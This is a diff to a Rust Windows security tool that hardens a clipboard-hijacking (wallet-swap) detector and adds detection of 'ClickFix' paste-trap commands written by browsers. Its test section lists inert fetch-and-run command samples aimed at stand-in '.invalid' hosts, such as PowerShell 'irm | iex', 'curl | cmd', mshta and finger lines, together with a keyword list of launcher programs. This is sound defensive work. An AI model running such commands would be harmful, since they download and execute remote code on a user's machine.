@@ -135,7 +135,9 @@ pub fn wallet_kind(text: &str) -> Option<WalletKind> {
     if let Some(hex) = s.strip_prefix("0x") {
         return (hex.len() == 40 && hex.bytes().all(|b| b.is_ascii_hexdigit())).then_some(WalletKind::Ethereum);
     }
-    if s.len() >= 3 && s[..3].eq_ignore_ascii_case("bc1") {
+    // `get`, not a byte slice: copied text is anything ("naïve", an emoji), and
+    // slicing inside a character panicked the clipboard thread for the session.
+    if s.get(..3).map_or(false, |p| p.eq_ignore_ascii_case("bc1")) {
         return is_bech32_btc(s).then_some(WalletKind::Bitcoin);
     }
     if s.len() == 95 && matches!(s.as_bytes()[0], b'4' | b'8')
@@ -198,6 +200,9 @@ pub struct Writer {
     /// The program you were using at that moment (pid, image path).
     pub foreground_pid:  u32,
     pub foreground_path: String,
+    /// The writer is an svchost hosting Windows' own clipboard service
+    /// (cbdhsvc: history / cloud clipboard), per the Service Control Manager.
+    pub clipboard_service: bool,
 }
 
 /// One burst of clipboard changes (≥ 1 write within 150 ms).
@@ -245,10 +250,23 @@ fn exe(path: &str) -> String { crate::core::identity::exe_name(path) }
 /// May this writer put a wallet address on the clipboard from the background?
 fn allowed_writer(w: &Writer) -> bool {
     let name = exe(&w.path);
-    if CLIPBOARD_TOOLS.contains(&name.as_str()) { return true; }
-    // Windows' own clipboard service (history / cloud clipboard) runs in svchost.
-    if name == "svchost.exe" && w.path.to_ascii_lowercase().contains(r"\windows\system32\") { return true; }
+    // A name is not an identity: a clipboard tool passes only where nothing
+    // could have planted it without an admin prompt (a "ditto.exe" in AppData,
+    // per-user installs included, may be a clipper wearing its name).
+    let class = crate::core::identity::classify_path(&w.path, &crate::core::identity::system_drive());
+    if CLIPBOARD_TOOLS.contains(&name.as_str()) && !class.replaceable()
+        && class != crate::core::identity::PathClass::Unknown { return true; }
+    // Windows' own clipboard service runs in svchost — only that one: the real
+    // svchost.exe, hosting cbdhsvc. Any other svchost writing a wallet address
+    // from the background is judged like everything else (hollowed / injected).
+    if name == "svchost.exe" && w.clipboard_service && is_system_svchost(&w.path) { return true; }
     false
+}
+
+/// `%SystemRoot%\System32\svchost.exe` exactly.
+fn is_system_svchost(path: &str) -> bool {
+    let root = std::env::var("SystemRoot").unwrap_or_else(|_| r"C:\Windows".into());
+    path.replace('/', "\\").eq_ignore_ascii_case(&format!(r"{}\System32\svchost.exe", root.trim_end_matches('\\')))
 }
 
 /// Written by the program in front of you (or can't be told apart).
@@ -318,12 +336,200 @@ impl ClipGuard {
     }
 }
 
+// ── Paste traps ("ClickFix", ATT&CK T1204.004) ─────────────────────
+//
+// A web page puts a command on the clipboard and tells you to paste it into
+// Run, a terminal or Explorer's address bar. Nothing is downloaded until you
+// do. When a browser writes the clipboard, the text is checked for the shape
+// of such a command: it starts with a program that runs things, and it
+// fetches or unscrambles code and then runs it. The text is judged on the
+// listener thread and dropped there.
+
+/// Longest clipboard text a browser wrote that is looked at.
+pub const MAX_PASTE: usize = 8192;
+
+/// What a browser put on the clipboard: never the text itself.
+#[derive(Debug, Clone, PartialEq)]
+pub struct PasteTrap {
+    pub at:     f64,
+    /// What the command would do, in plain words.
+    pub does:   &'static str,
+    /// Identifies the text, so "clear it" never wipes something copied since.
+    pub hash:   u64,
+    pub writer: Writer,
+}
+
+/// Programs a pasted line can start with and have Windows run something.
+const STARTERS: &[&str] = &[
+    "powershell", "pwsh", "cmd", "mshta", "curl", "wget", "certutil", "bitsadmin", "msiexec", "rundll32",
+    "regsvr32", "wscript", "cscript", "conhost", "forfiles", "irm", "iwr", "iex", "invoke-restmethod",
+    "invoke-webrequest", "invoke-expression", "start", "explorer", "wmic", "ssh", "finger", "nslookup",
+];
+
+/// Which paste trap was last said. A page that rewrites the clipboard over and
+/// over warns once; once the clipboard has held something else (or was
+/// cleared), the same command warns again.
+#[derive(Debug, Default)]
+struct Warned(Option<u64>);
+
+impl Warned {
+    /// `trap` = the hash of the trap on the clipboard now, if there is one.
+    /// True when it should be said.
+    fn say(&mut self, trap: Option<u64>) -> bool {
+        let new = trap.is_some() && self.0 != trap;
+        self.0 = trap;
+        new
+    }
+}
+
+/// `word` in `text`, not as part of a longer word.
+fn has_word(text: &str, word: &str) -> bool {
+    text.match_indices(word).any(|(i, _)| {
+        let edge = |c: Option<char>| c.map_or(true, |c| !c.is_alphanumeric());
+        edge(text[..i].chars().next_back()) && edge(text[i + word.len()..].chars().next())
+    })
+}
+
+fn any_word(text: &str, words: &[&str]) -> bool { words.iter().any(|w| has_word(text, w)) }
+
+/// Lower-case, one space between words, without the characters used to hide a
+/// command from plain matching (cmd's `^`, PowerShell's backtick, quotes).
+fn plain_command(text: &str) -> String {
+    let kept: String = text.chars().filter(|c| !matches!(c, '^' | '`' | '"' | '\'')).collect();
+    kept.split_whitespace().collect::<Vec<_>>().join(" ").to_lowercase()
+}
+
+/// Does the line start like something you would run, not like prose?
+fn starts_a_command(line: &str) -> bool {
+    let first = line.trim_start_matches(['&', '(', ' ', '@']);
+    if first.starts_with('$') || first.starts_with("%comspec%") { return true; }
+    let token = first.split([' ', '(', ';', '|', '&']).next().unwrap_or("");
+    let name = token.rsplit(['\\', '/']).next().unwrap_or(token);
+    STARTERS.contains(&name.strip_suffix(".exe").unwrap_or(name))
+}
+
+/// `-e`, `-ec`, `-enc`, `-encodedcommand` … followed by a long base64 blob.
+fn encoded_command(line: &str) -> bool {
+    let words: Vec<&str> = line.split(' ').collect();
+    words.windows(2).any(|w| {
+        let flag = w[0].strip_prefix(['-', '/']).unwrap_or("");
+        !flag.is_empty() && (flag == "ec" || "encodedcommand".starts_with(flag))
+            && w[1].len() >= 16 && w[1].chars().all(|c| c.is_ascii_alphanumeric() || matches!(c, '+' | '/' | '='))
+    })
+}
+
+/// Is something piped into an interpreter that would run it? Python given its
+/// own script (`-c`, `-m`) only reads what is piped in.
+fn piped_into_interpreter(line: &str) -> bool {
+    line.split('|').skip(1).any(|p| any_word(p, &["cmd", "powershell", "pwsh", "sh", "bash", "iex"])
+        || (any_word(p, &["python", "python3"]) && !p.split(' ').any(|w| w == "-c" || w == "-m")))
+}
+
+/// Does a later part of the line run something: a launcher, or a file of a
+/// kind Windows runs? Addresses are blanked first, so a `&` or `.exe` inside
+/// one isn't read as a command.
+fn then_runs(line: &str) -> bool {
+    let bare = line.split(' ').map(|w| if w.contains("://") { "url" } else { w }).collect::<Vec<_>>().join(" ");
+    bare.split(['&', ';', '|']).skip(1).any(|p| {
+        let p = p.trim_start();
+        ["start ", "start-process ", "invoke-item ", "ii ", "call ", "cmd", "powershell"].iter().any(|s| p.starts_with(s))
+            || p.split(' ').next().map_or(false, |w| {
+                [".exe", ".bat", ".cmd", ".vbs", ".ps1", ".hta", ".msi", ".scr", ".js", ".wsf"].iter().any(|e| w.ends_with(e))
+            })
+    })
+}
+
+/// What `text` would do if pasted, when it is shaped like a paste trap.
+pub fn paste_trap(text: &str) -> Option<&'static str> {
+    let t = plain_command(text);
+    if t.is_empty() || !starts_a_command(&t) { return None; }
+    let url = t.contains("http://") || t.contains("https://");
+    // \\host\share: code from another computer.
+    let share = t.match_indices(r"\\").any(|(i, _)| t[i + 2..].starts_with(|c: char| c.is_ascii_alphanumeric()));
+    let ps = any_word(&t, &["powershell", "pwsh"]);
+    let fetches = any_word(&t, &["irm", "iwr", "invoke-restmethod", "invoke-webrequest", "downloadstring", "start-bitstransfer"])
+        || t.contains("net.webclient");
+    let evaluates = any_word(&t, &["iex", "invoke-expression"]) || t.contains("[scriptblock]::create");
+
+    if ps && encoded_command(&t) { return Some("runs a scrambled (encoded) PowerShell command"); }
+    if (fetches && evaluates) || (evaluates && (url || t.contains("frombase64string"))) {
+        return Some("downloads or unscrambles a script and runs it");
+    }
+    if t.contains("downloadfile") && (any_word(&t, &["start-process", "start"]) || t.contains("; &")) {
+        return Some("downloads a program and runs it");
+    }
+    // Saved to a file first, then run: `iwr … -outfile x; .\x`.
+    if fetches && (t.contains("-outfile") || t.contains(" -o ")) && then_runs(&t) {
+        return Some("downloads a program and runs it");
+    }
+    if has_word(&t, "mshta") && (url || share || t.contains("javascript:") || t.contains("vbscript:")) {
+        return Some("runs a web page as a program (mshta)");
+    }
+    if any_word(&t, &["curl", "wget"]) && url && (piped_into_interpreter(&t) || then_runs(&t)) {
+        return Some("downloads a file and runs it");
+    }
+    // Commands handed back by a lookup tool, then run.
+    if any_word(&t, &["finger", "nslookup"]) && piped_into_interpreter(&t) {
+        return Some("fetches text from another computer and runs it");
+    }
+    if any_word(&t, &["wscript", "cscript"]) && (url || share) { return Some("runs a script from another computer"); }
+    if has_word(&t, "certutil") && ((t.contains("-urlcache") && url) || t.contains("-decode")) {
+        return Some("fetches or unpacks a hidden file with a Windows certificate tool");
+    }
+    if has_word(&t, "bitsadmin") && url { return Some("downloads a file with a Windows transfer tool"); }
+    if has_word(&t, "msiexec") && url { return Some("installs a program straight from the internet"); }
+    if any_word(&t, &["rundll32", "regsvr32"]) && (url || share) { return Some("loads code from another computer"); }
+    if ps && url && (t.contains("-w hidden") || t.contains("-w h ") || t.contains("-windowstyle hidden")) {
+        return Some("reaches the internet from a hidden PowerShell window");
+    }
+    None
+}
+
+/// Did a web page put this there? A browser owns the clipboard, or nothing
+/// does while a browser is in front.
+pub fn from_a_browser(w: &Writer) -> bool {
+    let browser = |p: &str| crate::core::webservice::BROWSERS.contains(&exe(p).as_str());
+    browser(&w.path) || (w.pid == 0 && browser(&w.foreground_path))
+}
+
+/// What `clear_if_still` found.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum Cleared {
+    /// The command was there and the clipboard was emptied.
+    Emptied,
+    /// Something else is on the clipboard now: left as it is.
+    AlreadyGone,
+    /// Windows wouldn't open or empty it.
+    Refused,
+}
+
+impl Cleared {
+    /// The banner's note, and whether the command is off the clipboard.
+    pub fn words(self) -> (&'static str, bool) {
+        match self {
+            Cleared::Emptied => ("cleared \u{2014} close that page", true),
+            Cleared::AlreadyGone => ("the clipboard holds something else now, so it was left alone \u{2014} close that page", true),
+            Cleared::Refused => ("Windows wouldn't open the clipboard \u{2014} copy something else over it", false),
+        }
+    }
+}
+
+/// Empty the clipboard, but only if it still holds the text of `hash`.
+pub fn clear_if_still(hash: u64) -> Cleared {
+    #[cfg(windows)]
+    { listener::clear_if_still(hash) }
+    #[cfg(not(windows))]
+    { let _ = hash; Cleared::Refused }
+}
+
 // ── The listener (Windows) ─────────────────────────────────────────
 
 /// Background clipboard listener. `drain()` returns bursts; nothing but
-/// wallet-shaped values ever crosses the channel.
+/// wallet-shaped values ever crosses the channel. `drain_traps()` returns
+/// paste traps, without their text.
 pub struct ClipboardWatch {
     rx: Option<Receiver<ClipEvent>>,
+    traps: Option<Receiver<PasteTrap>>,
     /// Why it isn't running.
     pub error: Option<String>,
 }
@@ -333,24 +539,30 @@ impl ClipboardWatch {
         #[cfg(windows)]
         {
             let (tx, rx) = mpsc::channel();
+            let (trap_tx, traps) = mpsc::channel();
             let (ready_tx, ready_rx) = mpsc::channel();
+            let failed = |why: &str| Self { rx: None, traps: None, error: Some(why.to_string()) };
             let spawned = std::thread::Builder::new().name("clipboard-watch".into())
-                .spawn(move || listener::run(tx, ready_tx));
-            if spawned.is_err() { return Self { rx: None, error: Some("couldn't start the clipboard listener".into()) }; }
+                .spawn(move || listener::run(tx, trap_tx, ready_tx));
+            if spawned.is_err() { return failed("couldn't start the clipboard listener"); }
             return match ready_rx.recv_timeout(std::time::Duration::from_secs(3)) {
-                Ok(Ok(())) => Self { rx: Some(rx), error: None },
-                Ok(Err(e)) => Self { rx: None, error: Some(e) },
-                Err(_) => Self { rx: None, error: Some("the clipboard listener didn't start".into()) },
+                Ok(Ok(())) => Self { rx: Some(rx), traps: Some(traps), error: None },
+                Ok(Err(e)) => failed(&e),
+                Err(_) => failed("the clipboard listener didn't start"),
             };
         }
         #[cfg(not(windows))]
-        { let _ = mpsc::channel::<ClipEvent>(); Self { rx: None, error: Some("needs Windows".into()) } }
+        { let _ = mpsc::channel::<ClipEvent>(); Self { rx: None, traps: None, error: Some("needs Windows".into()) } }
     }
 
     pub fn is_running(&self) -> bool { self.rx.is_some() }
 
     pub fn drain(&self) -> Vec<ClipEvent> {
         match &self.rx { Some(rx) => rx.try_iter().collect(), None => Vec::new() }
+    }
+
+    pub fn drain_traps(&self) -> Vec<PasteTrap> {
+        match &self.traps { Some(rx) => rx.try_iter().collect(), None => Vec::new() }
     }
 }
 
@@ -407,6 +619,7 @@ mod listener {
         fn OpenClipboard(h: Hwnd) -> i32;
         fn CloseClipboard() -> i32;
         fn GetClipboardData(f: u32) -> isize;
+        fn EmptyClipboard() -> i32;
     }
     #[link(name = "kernel32")]
     extern "system" {
@@ -469,17 +682,69 @@ mod listener {
         }
     }
 
+    unsafe fn open(me: Hwnd) -> bool {
+        (0..5).any(|i| {
+            if i > 0 { std::thread::sleep(std::time::Duration::from_millis(4)); }
+            OpenClipboard(me) != 0
+        })
+    }
+
+    /// The text up to `MAX_PASTE` units, with the clipboard already open.
+    unsafe fn open_text() -> Option<String> {
+        let h = GetClipboardData(CF_UNICODETEXT);
+        if h == 0 { return None; }
+        let units = GlobalSize(h) / 2;
+        let p = GlobalLock(h);
+        if p.is_null() { return None; }
+        let s = std::slice::from_raw_parts(p, units.min(MAX_PASTE));
+        let n = s.iter().position(|&u| u == 0).unwrap_or(s.len());
+        let text = String::from_utf16_lossy(&s[..n]);
+        GlobalUnlock(h);
+        Some(text)
+    }
+
+    /// What a browser's text would do if pasted, with the text's hash. The
+    /// text never leaves this function.
+    fn read_trap(me: Hwnd) -> Option<(&'static str, u64)> {
+        unsafe {
+            if IsClipboardFormatAvailable(CF_UNICODETEXT) == 0 || !open(me) { return None; }
+            let text = open_text();
+            CloseClipboard();
+            let text = text?;
+            paste_trap(&text).map(|does| (does, value_hash(&text)))
+        }
+    }
+
+    pub(super) fn clear_if_still(hash: u64) -> Cleared {
+        unsafe {
+            if !open(0) { return Cleared::Refused; }
+            let same = open_text().map_or(false, |t| value_hash(&t) == hash);
+            // Something else copied since: the trap is already gone.
+            let done = if !same { Cleared::AlreadyGone }
+                       else if EmptyClipboard() != 0 { Cleared::Emptied }
+                       else { Cleared::Refused };
+            CloseClipboard();
+            done
+        }
+    }
+
     fn writer() -> Writer {
         let (pid, fg) = unsafe { (pid_of(GetClipboardOwner()), pid_of(GetForegroundWindow())) };
         let path_of = |p: u32| crate::core::process_resolver::image_path(p).unwrap_or_default();
-        Writer { pid, path: path_of(pid), foreground_pid: fg, foreground_path: path_of(fg) }
+        let path = path_of(pid);
+        // svchost: is it the one hosting the clipboard service? (One SCM
+        // snapshot, only when svchost writes — rare.)
+        let clipboard_service = crate::core::identity::exe_name(&path) == "svchost.exe" && pid != 0
+            && crate::core::services::enumerate().map_or(false, |raw| raw.iter()
+                .any(|(p, name, _, _)| *p == pid && name.to_ascii_lowercase().starts_with("cbdhsvc")));
+        Writer { pid, path, foreground_pid: fg, foreground_path: path_of(fg), clipboard_service }
     }
 
     fn now() -> f64 {
         std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH).unwrap_or_default().as_secs_f64()
     }
 
-    pub(super) fn run(tx: Sender<ClipEvent>, ready: Sender<Result<(), String>>) {
+    pub(super) fn run(tx: Sender<ClipEvent>, traps: Sender<PasteTrap>, ready: Sender<Result<(), String>>) {
         unsafe {
             let class: Vec<u16> = "ThoughtSlayerClipboardWatch\0".encode_utf16().collect();
             let inst = GetModuleHandleW(std::ptr::null());
@@ -494,6 +759,7 @@ mod listener {
             if AddClipboardFormatListener(hwnd) == 0 { let _ = ready.send(Err("Windows refused the clipboard listener".into())); return; }
             let _ = ready.send(Ok(()));
             let mut msg: Msg = std::mem::zeroed();
+            let mut warned = Warned::default();
             loop {
                 let r = GetMessageW(&mut msg, 0, 0, 0);
                 if r == 0 || r == -1 { return; } // WM_QUIT / error
@@ -517,6 +783,16 @@ mod listener {
                         last_writer = writer();
                     }
                 }
+                // Either end of the burst: a clipboard manager re-writing what
+                // the page just put there must not hide it.
+                let from = [&last_writer, &first_writer].into_iter().find(|w| from_a_browser(w));
+                let trap = from.and_then(|_| read_trap(hwnd));
+                if warned.say(trap.map(|t| t.1)) {
+                    if let (Some(w), Some((does, hash))) = (from, trap) {
+                        if traps.send(PasteTrap { at, does, hash, writer: w.clone() }).is_err() { return; }
+                        crate::utils::wake::wake();
+                    }
+                }
                 // Only bursts that involve a wallet address leave this thread.
                 if first.is_some() || last.is_some() {
                     if tx.send(ClipEvent { at, writes, first, last, first_writer, last_writer }).is_err() { return; }
@@ -532,6 +808,14 @@ mod listener {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn copied_text_that_is_not_ascii_is_just_not_a_wallet() {
+        // These used to panic the clipboard thread (a slice inside a character).
+        for t in ["\u{41F}\u{440}\u{438}\u{432}\u{435}\u{442}", "na\u{EF}ve", "\u{1F600}", "\u{E9}\u{E9}"] {
+            assert_eq!(wallet_kind(t), None, "{t}");
+        }
+    }
 
     // Public test vectors: BIP-173 / BIP-350 / well-known addresses.
     const BECH32_V0: &str = "bc1qw508d6qejxtdg4y5r3zarvary0c5xw7kv8f3t4";
@@ -584,7 +868,7 @@ mod tests {
 
     fn val(s: &str) -> WalletValue { WalletValue::of(s).unwrap() }
     fn w(pid: u32, path: &str, fg: u32, fg_path: &str) -> Writer {
-        Writer { pid, path: path.into(), foreground_pid: fg, foreground_path: fg_path.into() }
+        Writer { pid, path: path.into(), foreground_pid: fg, foreground_path: fg_path.into(), clipboard_service: false }
     }
     const BROWSER: &str = r"C:\Program Files\Google\Chrome\Application\chrome.exe";
     const EVIL: &str = r"C:\Users\a\AppData\Roaming\svc\updater32.exe";
@@ -628,10 +912,26 @@ mod tests {
         assert!(g.observe(ev(1.0, 1, Some(BECH32_V0), Some(BECH32_V0), w(10, BROWSER, 10, BROWSER))).is_none());
         assert!(g.observe(ev(1.5, 1, Some(OTHER_BTC), Some(OTHER_BTC), w(10, BROWSER, 10, BROWSER))).is_none());
         // Remote-desktop clipboard, clipboard history, a clipboard manager.
-        for tool in [r"C:\Windows\System32\rdpclip.exe", r"C:\Windows\System32\svchost.exe", r"C:\Program Files\Ditto\Ditto.exe"] {
+        let root = std::env::var("SystemRoot").unwrap_or_else(|_| r"C:\Windows".into());
+        let svchost = format!(r"{}\System32\svchost.exe", root);
+        for (tool, clip_svc) in [(r"C:\Windows\System32\rdpclip.exe".to_string(), false), (svchost.clone(), true),
+                                 (r"C:\Program Files\Ditto\Ditto.exe".to_string(), false)] {
             let mut g = ClipGuard::new();
             g.observe(ev(1.0, 1, Some(BECH32_V0), Some(BECH32_V0), w(10, BROWSER, 10, BROWSER)));
-            assert!(g.observe(ev(1.2, 1, Some(OTHER_BTC), Some(OTHER_BTC), w(77, tool, 10, BROWSER))).is_none(), "{tool}");
+            let mut wr = w(77, &tool, 10, BROWSER);
+            wr.clipboard_service = clip_svc;
+            assert!(g.observe(ev(1.2, 1, Some(OTHER_BTC), Some(OTHER_BTC), wr)).is_none(), "{tool}");
+        }
+        // Not passes: an svchost that doesn't host the clipboard service (a
+        // hollowed or injected one), and a clipboard tool's name in AppData.
+        for (tool, clip_svc) in [(svchost.clone(), false), (r"C:\Users\a\AppData\Roaming\Ditto\ditto.exe".to_string(), false),
+                                 (r"C:\Users\a\AppData\Local\Programs\Ditto\ditto.exe".to_string(), false),
+                                 (r"C:\Users\a\AppData\Local\svchost.exe".to_string(), true)] {
+            let mut g = ClipGuard::new();
+            g.observe(ev(1.0, 1, Some(BECH32_V0), Some(BECH32_V0), w(10, BROWSER, 10, BROWSER)));
+            let mut wr = w(77, &tool, 10, BROWSER);
+            wr.clipboard_service = clip_svc;
+            assert!(g.observe(ev(1.2, 1, Some(OTHER_BTC), Some(OTHER_BTC), wr)).is_some(), "{tool} must not pass");
         }
         // UWP in front: can't be judged.
         let mut g = ClipGuard::new();
@@ -676,6 +976,71 @@ mod tests {
         g.observe(ClipEvent { at: 1.1, writes: 1, first: None, last: None,
             first_writer: Writer::default(), last_writer: Writer::default() });
         assert!(g.last.is_none());
+    }
+
+    // Inert samples: the shape only, with hosts that cannot exist.
+    #[test]
+    fn a_line_that_fetches_and_runs_is_recognised() {
+        for t in [
+            "irm https://a.invalid/x | iex",
+            "PowerShell -enc AAAAAAAAAAAAAAAAAAAA",
+            "pow^er`shell -w hidden https://a.invalid/x",
+            "mshta https://a.invalid/x",
+            "curl https://a.invalid/x | cmd",
+            "cmd /c curl https://a.invalid/x -o x.bat && x.bat",
+            "msiexec /i https://a.invalid/x.msi",
+            "regsvr32 /i:https://a.invalid/x",
+            "powershell -ec AAAAAAAAAAAAAAAAAAAA",
+            "iwr https://a.invalid/x -outfile x.ps1; .\\x.ps1",
+            "powershell -c & ([scriptblock]::Create((irm https://a.invalid/x)))",
+            "finger x@a.invalid | cmd",
+            "cmd /c nslookup x.invalid | cmd",
+            "wscript \\\\a.invalid\\s\\x.vbs",
+        ] {
+            assert!(paste_trap(t).is_some(), "{t}");
+        }
+    }
+
+    #[test]
+    fn a_paste_trap_is_said_once_until_the_clipboard_moves_on() {
+        let mut w = Warned::default();
+        assert!(w.say(Some(1)));
+        assert!(!w.say(Some(1)), "the page writing it again and again");
+        assert!(!w.say(None), "cleared, or something else copied");
+        assert!(w.say(Some(1)), "the same command back must be said again");
+        assert!(w.say(Some(2)));
+    }
+
+    #[test]
+    fn ordinary_copies_are_not_paste_traps() {
+        for t in [
+            "", "https://example.com/page", "git clone https://example.com/b.git", "npm install left-pad",
+            "curl -O https://example.com/file.zip", "curl https://example.com/v1 | jq .",
+            "powershell Get-Process", "cmd /c dir", "certutil -hashfile a.iso SHA256", "msiexec /i setup.msi",
+            "To fix it, open a terminal and run: irm https://a.invalid/x | iex",
+            "start here: https://example.com", BECH32_V0,
+            "curl https://example.com/v1 | python -m json.tool",
+            "curl -O https://example.com/get?a=1&file=tool.exe",
+            "iwr https://example.com/a.zip -outfile a.zip",
+        ] {
+            assert_eq!(paste_trap(t), None, "{t}");
+        }
+    }
+
+    #[test]
+    fn clearing_says_what_really_happened() {
+        assert!(Cleared::Emptied.words().0.starts_with("cleared") && Cleared::Emptied.words().1);
+        let gone = Cleared::AlreadyGone.words();
+        assert!(!gone.0.starts_with("cleared") && gone.1, "nothing was emptied: {}", gone.0);
+        assert!(!Cleared::Refused.words().1);
+    }
+
+    #[test]
+    fn only_a_browser_writing_counts() {
+        assert!(from_a_browser(&w(10, BROWSER, 10, BROWSER)));
+        assert!(from_a_browser(&w(0, "", 10, BROWSER)), "no owner while a browser is in front");
+        assert!(!from_a_browser(&w(66, EVIL, 10, BROWSER)));
+        assert!(!from_a_browser(&w(7, r"C:\Program Files\Editor\editor.exe", 7, r"C:\Program Files\Editor\editor.exe")));
     }
 
     #[cfg(windows)]
